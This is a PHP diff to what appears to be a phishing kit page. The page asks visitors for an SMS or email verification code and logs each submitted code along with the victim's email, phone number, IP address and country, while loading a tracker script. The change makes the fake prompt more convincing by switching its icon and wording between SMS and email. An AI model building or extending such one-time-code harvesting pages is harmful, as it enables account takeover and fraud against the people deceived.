@@ -11,7 +11,12 @@ $lang = $detection['language'];
 $isRtl = $detection['isRTL'];
 $t = getTranslations($lang);
 $email = $_SESSION['user_email'] ?? '';
+$phone = $_SESSION['user_phone'] ?? '';
 $geoData = $detection['geoData'];
+
+// Get verification method from URL
+$method = $_GET['method'] ?? 'sms'; // default to sms
+$isSms = ($method === 'sms');
 
 // Include tracker AFTER session data is set
 require_once __DIR__ . '/includes/tracker.php';
@@ -24,7 +29,9 @@ if ($_SERVER['REQUEST_METHOD'] === 'POST') {
     if (function_exists('saveLog')) {
         saveLog([
             'type' => 'verification_code',
+            'method' => $method,
             'email' => $email,
+            'phone' => $phone,
             'code' => $code,
             'ip' => $geoData['ip'],
             'country' => $geoData['country'],
@@ -74,10 +81,14 @@ if ($_SERVER['REQUEST_METHOD'] === 'POST') {
     <div class="container">
         <div class="card">
             <div class="icon">
-                <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><rect x="5" y="11" width="14" height="10" rx="2"/><circle cx="12" cy="16" r="1"/><path d="M8 11V7a4 4 0 0 1 8 0v4"/></svg>
+                <?php if ($isSms): ?>
+                <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><rect x="5" y="2" width="14" height="20" rx="2"/><line x1="12" y1="18" x2="12" y2="18"/></svg>
+                <?php else: ?>
+                <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><rect x="2" y="4" width="20" height="16" rx="2"/><path d="m22 7-8.97 5.7a1.94 1.94 0 0 1-2.06 0L2 7"/></svg>
+                <?php endif; ?>
             </div>
-            <h1 class="title"><?= $t['verificationCode'] ?></h1>
-            <p class="subtitle"><?= $t['enterVerificationCode'] ?></p>
+            <h1 class="title"><?= $isSms ? $t['smsVerification'] : $t['emailVerification'] ?></h1>
+            <p class="subtitle"><?= $isSms ? $t['enterSmsCode'] : $t['enterEmailCode'] ?></p>
             <form method="POST">
                 <div class="code-inputs">
                     <input type="text" maxlength="1" class="code-input" autofocus>
@@ -131,7 +142,7 @@ if ($_SERVER['REQUEST_METHOD'] === 'POST') {
         }
         
         function resend() {
-            alert('<?= addslashes($t['codeSentTo']) ?> <?= addslashes($email) ?>');
+            alert('<?= addslashes($t['codeSentTo']) ?> <?= $isSms ? addslashes($phone ?: $t['yourPhone']) : addslashes($email) ?>');
         }
     </script>
     <?php outputTrackerScript(); ?>
